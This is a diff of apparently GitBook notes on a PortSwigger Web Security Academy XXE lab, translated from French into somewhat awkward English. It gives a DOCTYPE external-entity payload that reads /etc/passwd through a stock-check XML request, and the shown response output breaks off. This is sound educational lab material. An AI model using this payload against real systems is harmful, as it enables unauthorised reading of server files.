@@ -1,18 +1,37 @@
 ---
+description: >-
+  XXE to Play Files with External Entries notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: file-code
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# XXE to Play Files with External Entries
 
-# XXE pour lire des fichiers avec des entités externes
-
-### Exploiting XXE using external entities to retrieve files
+### Exploiting XXE Using External Entities to Retrieve Files
 
 {% embed url="https://portswigger.net/web-security/xxe/lab-exploiting-xxe-to-retrieve-files" %}
 
-Exploiter une vulnérabilité XXE en déclarant une entité externe pour récupérer le contenu d’un fichier (ici `/etc/passwd`) à partir de la fonctionnalité **Check stock** qui parse du XML et renvoie les valeurs inattendues.
+Exploit a XXE vulnerability by declaring an external entity to recover the content of a file (here `/etc/passwd`) from the **Check stock** feature that parses from XML and returns unexpected values.
 
 <figure><img src="../../.gitbook/assets/{A852E010-EDA9-406D-94D2-4EB4E19FC64A}.png" alt=""><figcaption></figcaption></figure>
 
-La fonctionnalité envoie du XML comme ceci :
+The feature sends XML like this:
 
 {% code overflow="wrap" %}
 ```xml
@@ -30,7 +49,7 @@ La fonctionnalité envoie du XML comme ceci :
 
 <figure><img src="../../.gitbook/assets/{990372C5-B25E-40B1-A8E8-20901B618736}.png" alt=""><figcaption></figcaption></figure>
 
-Si on remplace la valeur numérique de `<productId>` par une chaîne, cette valeur est reflétée dans la réponse (utile pour l’exploitation) :
+If the numerical value of `<productId>` is replaced by a string, this value is reflected in the response (useful for operation):
 
 ```xml
 <productId>
@@ -40,19 +59,19 @@ test
 
 <figure><img src="../../.gitbook/assets/{4BD6982A-23CF-492F-B64C-4C8C6D5126BB}.png" alt=""><figcaption></figcaption></figure>
 
-1. Déclarer une entité externe dans une déclaration DOCTYPE qui pointe sur le fichier système.
+1. Report an external entity in a DOCTYPE statement that points to the system file.
 
 ```xml
 <!DOCTYPE foo [<!ENTITY myFile SYSTEM "file:///etc/passwd">]>
 ```
 
-2. Appeler cette entité dans le champ `<productId>` qui est renvoyé par l’application.
+2. Call this entity in the `<productId>` field that is returned by the application.
 
 ```
 &myFile;
 ```
 
-3. La réponse devrait alors contenir le contenu du fichier ciblé (`/etc/passwd`).
+3. The response should then contain the content of the target file (`/etc/passwd`).
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
